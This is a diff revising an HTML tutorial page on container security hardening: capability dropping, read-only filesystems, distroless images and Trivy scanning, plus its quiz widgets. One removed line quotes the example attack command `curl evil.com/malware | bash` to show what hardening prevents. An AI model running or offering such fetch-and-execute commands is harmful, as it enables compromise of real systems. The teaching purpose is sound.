@@ -26,71 +26,70 @@
   <span class="lesson-kicker"><span class="n">Lesson 07</span> · Container Hardening</span>
 
   <h1 class="lesson-title">Container Security Hardening: Distroless, Capabilities, and Scanning</h1>
-  <p class="lesson-lede">
-    Enterprise container security: Distroless base images (GoogleContainerTools), dropping Linux capabilities (`cap-drop ALL`), and image vulnerability scanning (Trivy).
-  </p>
+  <p class="lesson-lede">Suppose a bug lets a stranger run commands inside shelf. What can they do next? That depends on what you left in the box: a shell, a package manager, spare privileges, a writable disk.</p>
 
   <div class="lesson-meta">
-    <span><b>Time</b> ~10 min</span>
-    <span><b>Win</b> You know how to harden container images using distroless bases, capability dropping, and automated Trivy scanning.</span>
-    <span><b>Mission link</b> Mastering container security hardening: distroless, capabilities, and scanning across modern software engineering</span>
+    <span><b>Time</b> ~15 min</span>
+    <span><b>Win</b> Remove rights and tools a container does not need, and scan what remains</span>
+    <span><b>Mission link</b> Assume the application will have a bug, and limit what it costs</span>
   </div>
 
-  <h2><span class="n">1</span>Core principles of Container Security Hardening: Distroless, Capabilities, and Scanning</h2>
-  <p>If an attacker achieves Remote Code Execution (RCE) in an application running on Ubuntu, their first action is running `curl evil.com/malware | bash`. But what if there is <strong>no bash, no sh, no curl, and no package manager inside the container</strong>? The attacker is completely neutralized.</p>
+  <h2><span class="n">1</span>Take away rights</h2>
+<p>Linux splits root's powers into pieces called <b>capabilities</b>, such as the right to change file ownership. Docker already gives containers only an allowed subset. The recommended practice goes further: remove every capability the process does not explicitly need. <code>--cap-drop ALL</code> removes them, and <code>--cap-add</code> returns the few you can justify. The opposite, <code>--privileged</code>, grants them all plus access to host devices.</p>
+  <pre><code data-lang="bash">docker run --user 10001:10001 --cap-drop ALL \
+  --security-opt no-new-privileges \
+  --read-only --tmpfs /tmp shelf:1.4</code></pre>
+<p>The other options stack with it. <code>--user</code> avoids root. <code>no-new-privileges</code> stops processes from gaining privileges, so tools like <code>sudo</code> stop working. <code>--read-only</code> makes the container's root filesystem read-only, and <code>--tmpfs /tmp</code> gives back one in-memory scratch directory. Add them one at a time and test: a program that writes somewhere you forgot will tell you.</p>
+<p>One thing undoes all of this: handing a container control of the Docker daemon, or mounting the host's root directory into it. The daemon normally runs as root, and only trusted users should control it.</p>
+  <pre><code data-lang="python">attack = {"write to /app": "writable", "use a capability": "caps", "open a shell": "shell"}
 
-  <div class="note">
-    <span class="note-label">Key idea</span>
-    Enterprise container security: Distroless base images (GoogleContainerTools), dropping Linux capabilities (`cap-drop ALL`), and image vulnerability scanning (Trivy).
-  </div>
+def possible(has):
+    return [action for action, needs in attack.items() if needs in has]
 
+print("default: ", possible({"writable", "caps", "shell"}))
+print("hardened:", possible({"shell"}))
+print("and no shell in the image:", possible(set()))</code></pre>
+  <pre><code data-lang="text">default:  ['write to /app', 'use a capability', 'open a shell']
+hardened: ['open a shell']
+and no shell in the image: []</code></pre>
+<p>This is a toy, not a threat model. Each removed item closes one path; none of them fixes the original bug, which can still read whatever shelf itself can read.</p>
+<p>Apply these in the order of least surprise. A non-root user comes first and usually needs only file ownership to be right. Dropping capabilities is next; a web service listening on a high port such as 8000 often needs none, but test it. A read-only filesystem is last, because libraries sometimes write cache files where you did not expect.</p>
+
+  <h2><span class="n">2</span>Take away tools: distroless</h2>
+<p><b>Distroless</b> images, published by Google, contain only your application and its runtime dependencies. They have no package manager, no shell and no other programs you would expect from a Linux distribution. An intruder finds much less to work with, and there is less software to patch.</p>
+<p>You use one as the final stage of a multi-stage build, copying your program in. Because there is no shell, <code>ENTRYPOINT</code> must be written in the JSON list form. Debugging also changes: you cannot open a shell in the normal image, so the project offers separate <code>:debug</code> tags that include a small one.</p>
   <div id="predict1"></div>
 
-  <h2><span class="n">2</span>Standard Ubuntu vs Distroless Image</h2>
-  <p>Three Pillars of <strong>Container Security Hardening</strong>:</p>
-
-  <div id="diagram1"></div>
-
-  <h2><span class="n">3</span>Linux Capabilities Hardening</h2>
-  <ul><li><strong>1. Distroless Base Images (Google):</strong> <code>gcr.io/distroless/python3</code> contains only Python and essential C-libraries. No `/bin/sh`, no `apt`, no `wget`. If an attacker exploits a code vulnerability, they cannot launch a shell or download binaries!</li><li><strong>2. Dropping Linux Kernel Capabilities (`--cap-drop ALL`):</strong> By default, Linux containers possess capabilities like `CAP_CHOWN` and `CAP_NET_RAW`. Dropping all capabilities and adding back only what is needed prevents container escape exploits: <code>--cap-drop ALL --cap-add NET_BIND_SERVICE</code>.</li><li><strong>3. Automated Vulnerability Scanning in CI (Trivy / Docker Scout):</strong> Scan container images in GitHub Actions before pushing to production registries. Trivy scans OS packages and Python wheels against CVE databases, blocking images with Critical vulnerabilities!</li></ul><pre><code># Running an Automated Container Security Scan with Trivy in CI:
-# (GitHub Actions step)
-- name: Scan Image for Vulnerabilities
-  uses: aquasecurity/trivy-action@master
-  with:
-    image-ref: 'company/production-api:latest'
-    format: 'table'
-    exit-code: '1' # Fails the build if CRITICAL vulnerabilities exist!
-    severity: 'CRITICAL,HIGH'</code></pre><div class="callout"><p><strong>The Distroless Rule:</strong> If an application does not need a shell to run in production, do not include a shell in the container. Attackers cannot spawn what does not exist.</p></div>
-
-  <div id="trace1"></div>
-
-  <h2><span class="n">4</span>Practice</h2>
-  <p>Complete the container hardening sentence</p>
-
-  <div id="fill1"></div>
+  <h2><span class="n">3</span>Scan what is left</h2>
+<p>A small image still contains software, and flaws are found in software after you ship it. A scanner compares what is inside the image with known vulnerability data. <b>Trivy</b> is one open source scanner; by default <code>trivy image</code> looks for vulnerabilities and secrets.</p>
+  <pre><code data-lang="bash">trivy image --severity HIGH,CRITICAL --exit-code 1 shelf:1.4</code></pre>
+<p><code>--severity</code> limits what is reported, and <code>--exit-code 1</code> makes the command fail when something is found, which stops a build pipeline. <code>--ignore-unfixed</code> hides findings with no fix available, which keeps the list actionable but does not make those flaws go away. A clean result means nothing known was found, not that the image is safe. Scan again on a schedule, because an image that passed last month may not pass today.</p>
+<p>Decide in advance what a finding means for your team, or the step will be switched off the first time it blocks a release. A workable rule is to fail on severe findings that have a fix, update the base image or package, rebuild and scan again. Rebuilding matters: a container already running does not pick up a fix by itself.</p>
+  <div id="fill2"></div>
 
   <div class="win">
     <h3>✓ Your win for today</h3>
-    <p>You know how to harden container images using distroless bases, capability dropping, and automated Trivy scanning.</p>
+    <p>You can harden a run command and add a vulnerability scan that fails a build.</p>
   </div>
+
+  <h2><span class="n">4</span>Check yourself</h2>
+  <p>Answer from memory, without scrolling back up.</p>
+  <div id="quiz"></div>
 
   <h2><span class="n">5</span>Do this next</h2>
   <ol>
-    <li>Audit your project code and identify where container security hardening: distroless, capabilities, and scanning applies.</li>
-    <li>Author a unit test or verification script exercising container security hardening: distroless, capabilities, and scanning.</li>
-    <li>Document team architectural conventions regarding container security hardening: distroless, capabilities, and scanning.</li>
+    <li>Run your own container with a read-only filesystem and note what breaks.</li>
+    <li>Go on to <a href="0008-packaging-deploying-production-container.html">Lesson 08</a>.</li>
   </ol>
 
   <div class="note">
     <span class="note-label">Primary source</span>
-    Industry standards and best practices for Container Security Hardening: Distroless, Capabilities, and Scanning.
+    <a href="https://github.com/GoogleContainerTools/distroless">GoogleContainerTools: distroless</a>, on what the images contain. Also <a href="https://docs.docker.com/engine/security/">Docker Engine security</a> and the <a href="https://trivy.dev/latest/docs/references/configuration/cli/trivy_image/">trivy image options</a>.
   </div>
 
   <div class="ask-teacher">
-    <b>Stuck, or curious?</b> Ask Labby, your eye assistant — there are no bad questions here.
+    <b>Stuck, or curious?</b> Ask Labby anything: "how do I debug a container with no shell?", "which capabilities does my app need?". There are no bad questions here.
   </div>
-
-  <div id="quiz"></div>
 
   <div id="lessonNav"></div>
 
@@ -108,124 +107,83 @@
 <script src="../../../assets/js/teach/widgets.js"></script>
 <script>
   TeachWidgets.predict("#predict1", {
-    q: "What is a 'Distroless' container image, and why does it represent the pinnacle of container security?",
-    a: ["An image that contains only the application and its runtime dependencies, containing ZERO package managers (apt), ZERO shells (bash/sh), and ZERO OS utilities","An image that runs without a computer","An image without a Dockerfile","A broken Linux distribution"],
-    c: 0,
-    why: "Distroless images contain no shells, package managers, or utilities, making it nearly impossible for attackers to run shell scripts or tools."
-  });
+  "q": "The final stage is distroless and ends with ENTRYPOINT \"myapp\" in shell form. What goes wrong?",
+  "a": [
+    "The image grows a shell",
+    "Nothing, it runs as usual",
+    "There is no shell to run it"
+  ],
+  "c": 2,
+  "why": "Shell form asks /bin/sh to start the command, and the image has no shell."
+});
 
-  TeachWidgets.diagram("#diagram1", {
-    boxes: [
-      {
-            "title": "Standard Ubuntu Image (Vulnerable)",
-            "lines": [
-                  "Includes bash, sh, apt, curl, python",
-                  "Size: 600MB+ | 40+ known CVEs",
-                  "Attacker can download and run rootkits"
-            ]
-      },
-      {
-            "title": "Google Distroless Image (Hardened)",
-            "lines": [
-                  "Contains ONLY python binary and app code",
-                  "Zero shells (/bin/sh deleted!), zero apt",
-                  "Size: 50MB | Near-zero CVEs | Shell exploits fail!"
-            ]
-      }
-]
-  });
-
-  TeachWidgets.trace("#trace1", {
-    code: [
-      "# Tracing Container Security Hardening: Distroless, Capabilities, and Scanning",
-      "def execute_flow():",
-      "    # Enterprise container security: Distroless base ima...",
-      "    return True"
-],
-    steps: [
-      {
-            "line": 1,
-            "vars": {
-                  "phase": "Initialize",
-                  "concept": "Container Security Hardening: Distroless, Capabilities, and Scanning"
-            }
-      },
-      {
-            "line": 2,
-            "vars": {
-                  "phase": "Execution",
-                  "state": "Active"
-            }
-      },
-      {
-            "line": 4,
-            "vars": {
-                  "phase": "Result",
-                  "status": "Success"
-            }
-      },
-      {
-            "line": 1,
-            "vars": {
-                  "step": "--cap-drop ALL"
-            }
-      },
-      {
-            "line": 2,
-            "vars": {
-                  "step": "--cap-add NET_BIND_SERVICE"
-            }
-      }
-]
-  });
-
-  TeachWidgets.fill("#fill1", {
-    label: "From memory — fill in the core terms",
-    lines: [
-      "Google {1} container images contain zero shells and package managers to defeat attackers, while automated {2} scans block images with critical CVEs in CI."
-],
-    blanks: [
-      {
-            "a": [
-                  "distroless"
-            ],
-            "why": "Images containing only runtime without OS utilities"
-      },
-      {
-            "a": [
-                  "Trivy"
-            ],
-            "why": "Open-source container vulnerability scanner"
-      }
-]
-  });
+  TeachWidgets.fill("#fill2", {
+  "label": "Harden the run",
+  "lines": [
+    "docker run --cap-<0> ALL --<1>-only shelf:1.4"
+  ],
+  "blanks": [
+    {
+      "a": [
+        "drop"
+      ],
+      "why": "--cap-drop removes capabilities."
+    },
+    {
+      "a": [
+        "read"
+      ],
+      "why": "--read-only protects the root filesystem."
+    }
+  ]
+});
 
   TeachQuiz.mount("#quiz", [
-    {
-      q: "What happens if an attacker achieves Remote Code Execution (RCE) in a Distroless container image?",
-      a: ["The attacker cannot spawn an interactive shell (e.g. /bin/bash or /bin/sh) or download external malware tools because no shells or package managers exist in the image","The host computer shuts down","The attacker gains root access immediately","The container deletes the internet"],
-      c: 0,
-      why: "Distroless images lack shells and package managers, preventing attackers from spawning interactive shell sessions."
-    },
-    {
-      q: "What open-source tool is the industry standard for scanning container images for vulnerabilities in CI/CD pipelines?",
-      a: ["Trivy (by Aqua Security)","Git","React","WordPress"],
-      c: 0,
-      why: "Trivy is a fast, comprehensive security scanner for container images, filesystems, and Git repositories."
-    },
-    {
-      q: "What does the '--cap-drop ALL' Docker flag do?",
-      a: ["It revokes all default Linux root capabilities (like raw packet creation or ownership modifications) from the container's processes","It makes the container run in all-caps","It deletes all files","It turns off the CPU"],
-      c: 0,
-      why: "--cap-drop ALL removes all discretionary kernel capabilities, strictly confining container privileges."
-    },
-    {
-      q: "Why is scanning third-party base images (like python:3.12 or node:20) necessary before using them in production?",
-      a: ["Upstream base images regularly accumulate unpatched operating system vulnerabilities (CVEs) that must be updated or patched","Base images expire after 30 days","Base images are copyright protected","It is required by Python syntax"],
-      c: 0,
-      why: "Regular scanning ensures that upstream base image vulnerabilities are caught and updated promptly."
-    }
-  ]);
+  {
+    "q": "What does --cap-drop ALL do?",
+    "a": [
+      "Blocks every network connection",
+      "Deletes all of the image's files",
+      "Stops the container",
+      "Removes Linux capabilities"
+    ],
+    "c": 3,
+    "why": "Capabilities are slices of root's power. Networking and files are controlled separately."
+  },
+  {
+    "q": "What is missing from a distroless image?",
+    "a": [
+      "The runtime your application depends on to start",
+      "All environment variables",
+      "Your application",
+      "A shell and a package manager"
+    ],
+    "c": 3,
+    "why": "It keeps the application and runtime and drops general tools."
+  },
+  {
+    "q": "A scan reports no vulnerabilities. What may you conclude?",
+    "a": [
+      "The application code has no bugs",
+      "Nothing known was found then",
+      "The image has no flaws at all",
+      "It never needs scanning again"
+    ],
+    "c": 1,
+    "why": "Scanners match known data at one moment. New flaws are published later."
+  },
+  {
+    "q": "Which option makes a finding fail a pipeline step?",
+    "a": [
+      "--read-only on the scan",
+      "--exit-code 1",
+      "--severity on its own",
+      "--ignore-unfixed"
+    ],
+    "c": 1,
+    "why": "Severity only filters the report. The exit code is what a pipeline reacts to."
+  }
+]);
 </script>
 </body>
 </html>
